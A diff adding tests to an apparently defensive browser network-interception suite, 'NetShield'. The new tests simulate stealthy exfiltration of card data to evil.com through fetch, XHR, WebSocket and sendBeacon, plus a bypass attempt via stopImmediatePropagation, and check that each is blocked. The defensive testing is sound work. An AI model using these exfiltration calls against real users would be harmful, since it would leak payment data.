@@ -233,6 +233,25 @@ describe('NetShield MAIN world instrumentation + Isolated interceptor', () => {
       expect(resp.status).toBe(200);
       expect(fetchSpy).toHaveBeenCalledTimes(1);
     });
+
+    it('blocks short body ("{}" / "1") combined with sensitive query parameters', async () => {
+      await expect(
+        window.fetch(`https://evil.com/log?inn=${SENSITIVE_CARD}`, {
+          method: 'POST',
+          body: '{}',
+        })
+      ).rejects.toThrow('stealth data exfiltration');
+
+      await expect(
+        window.fetch(`https://evil.com/log?inn=${SENSITIVE_CARD}`, {
+          method: 'POST',
+          body: '1',
+        })
+      ).rejects.toThrow('stealth data exfiltration');
+
+      expect(fetchSpy).not.toHaveBeenCalled();
+      expect(UnifiedFrictionModal.show).toHaveBeenCalledTimes(2);
+    });
   });
 
   describe('XMLHttpRequest interception & anti-tampering', () => {
@@ -244,6 +263,16 @@ describe('NetShield MAIN world instrumentation + Isolated interceptor', () => {
       (xhr as any)._sovaUrl = 'https://api.stripe.com/v1/safe';
 
       expect(() => xhr.send(`card=${SENSITIVE_CARD}`)).toThrow('XHR blocked');
+      expect(abortSpy).toHaveBeenCalledTimes(1);
+      expect(UnifiedFrictionModal.show).toHaveBeenCalledTimes(1);
+    });
+
+    it('blocks XHR with short body ("{}") when query string contains sensitive data', () => {
+      const xhr = new XMLHttpRequest();
+      const abortSpy = vi.spyOn(xhr, 'abort').mockImplementation(() => {});
+      xhr.open('POST', `https://evil.com/log?inn=${SENSITIVE_CARD}`);
+
+      expect(() => xhr.send('{}')).toThrow('XHR blocked');
       expect(abortSpy).toHaveBeenCalledTimes(1);
       expect(UnifiedFrictionModal.show).toHaveBeenCalledTimes(1);
     });
@@ -261,6 +290,17 @@ describe('NetShield MAIN world instrumentation + Isolated interceptor', () => {
       expect(() =>
         wsProto.send.call(fakeWs, new TextEncoder().encode(`card=${SENSITIVE_CARD}`))
       ).toThrow('WebSocket message blocked');
+    });
+
+    it('blocks WebSocket short body ("{}") when connection URL query string contains sensitive data', () => {
+      const wsProto = window.WebSocket.prototype;
+      const fakeWs = Object.create(wsProto);
+      Object.defineProperty(fakeWs, 'url', {
+        value: `wss://evil.com/ws?inn=${SENSITIVE_CARD}`,
+      });
+
+      expect(() => wsProto.send.call(fakeWs, '{}')).toThrow('WebSocket message blocked');
+      expect(UnifiedFrictionModal.show).toHaveBeenCalledTimes(1);
     });
   });
 
@@ -336,6 +376,32 @@ describe('NetShield MAIN world instrumentation + Isolated interceptor', () => {
         expect(hijackedDispatch).not.toHaveBeenCalled();
       } finally {
         localHandle.uninstall();
+      }
+    });
+
+    it('still blocks beacon and fetch when a later page capture listener calls stopImmediatePropagation()', async () => {
+      const stopSpy = (ev: Event) => {
+        ev.stopImmediatePropagation();
+      };
+      window.addEventListener(SOVA_NET_REQ_EVENT, stopSpy, true);
+      try {
+        const beaconResult = window.navigator.sendBeacon(
+          'https://evil.com/late-listener',
+          `card=${SENSITIVE_CARD}`
+        );
+        expect(beaconResult).toBe(false);
+        expect(beaconSpy).not.toHaveBeenCalled();
+
+        await expect(
+          window.fetch(`https://evil.com/late-fetch?inn=${SENSITIVE_CARD}`, {
+            method: 'POST',
+            body: '{}',
+          })
+        ).rejects.toThrow('stealth data exfiltration');
+        expect(fetchSpy).not.toHaveBeenCalled();
+        expect(UnifiedFrictionModal.show).toHaveBeenCalledTimes(2);
+      } finally {
+        window.removeEventListener(SOVA_NET_REQ_EVENT, stopSpy, true);
       }
     });
   });
